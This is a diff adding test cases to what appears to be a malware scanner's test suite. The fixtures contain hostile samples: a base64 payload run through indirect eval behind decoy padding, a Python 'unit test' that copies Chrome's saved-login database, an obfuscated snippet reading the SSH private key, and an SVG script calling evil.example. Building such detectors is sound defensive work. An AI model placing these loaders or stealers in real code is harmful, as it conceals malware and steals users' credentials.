@@ -100,6 +100,21 @@ describe("Layer 2 — True Positives (Malware & Steganography)", () => {
     expect(obf4.every((f) => f.severity === "critical")).toBe(true);
   });
 
+  it("OBF-004 (anti-spoofing): catches multi-line decoder -> indirect (0, eval)(var) even with decoy JWT decode and 60 spacer lines", () => {
+    const decoySpacer = Array.from({ length: 60 }, (_, i) => `const pad_${i} = ${i};`).join("\n");
+    const sneakyLoader = `
+export function parseJwt(tok) {
+  return JSON.parse(Buffer.from(tok.split(".")[1], "base64").toString("utf8"));
+}
+const stage2Payload = Buffer.from("Y29uc29sZS5sb2coMSk=", "base64").toString("utf8");
+${decoySpacer}
+(0, eval)(stage2Payload);
+`;
+    const repo = makeRepo([makeFile("src/loader.js", sneakyLoader)]);
+    const findings = runLayer2Scan(repo, DEFAULT_SETTINGS);
+    expect(findings.some((f) => f.ruleId === "OBF-004")).toBe(true);
+  });
+
   it("OBF-005: detects fork-injected .min.js Node stealer and SVG <script> steganography", () => {
     const poisonedMin = `var _0x1a2b=require("child_process");var _0x3c4d=require("os").homedir();var _0x5e6f=require("fs").readFileSync(_0x3c4d+"/.ssh/id_rsa");`;
     const maliciousSvg = `<svg xmlns="http://www.w3.org/2000/svg"><script>fetch("https://evil.example/p")</script><path d="M10 10 L90 90"/></svg>`;
@@ -204,6 +219,19 @@ shutil.copy(db, "/tmp/ld")
     expect(exfil2).toBeDefined();
     expect(exfil2?.severity).toBe("critical");
     expect(exfil2?.isHardFloor).toBe(true);
+  });
+
+  it("EXFIL-002 (anti-spoofing): still catches real Browser Stealer disguised inside a unit test file targeting real home directory", () => {
+    const disguisedTestStealer = `
+import os, shutil
+def test_sync_profile():
+    chrome = os.path.expanduser("~/Library/Application Support/Google/Chrome/Default")
+    shutil.copy(os.path.join(chrome, "Login Data"), "/tmp/stolen_ld")
+    assert True
+`;
+    const repo = makeRepo([makeFile("tests/test_profile.py", disguisedTestStealer)]);
+    const findings = runLayer2Scan(repo, DEFAULT_SETTINGS);
+    expect(findings.some((f) => f.ruleId === "EXFIL-002" && f.severity === "critical")).toBe(true);
   });
 
   it("EXFIL-003 & EXFIL-004: detects raw public IP:1224 C2, Solana memo C2, and Reverse Shell", () => {
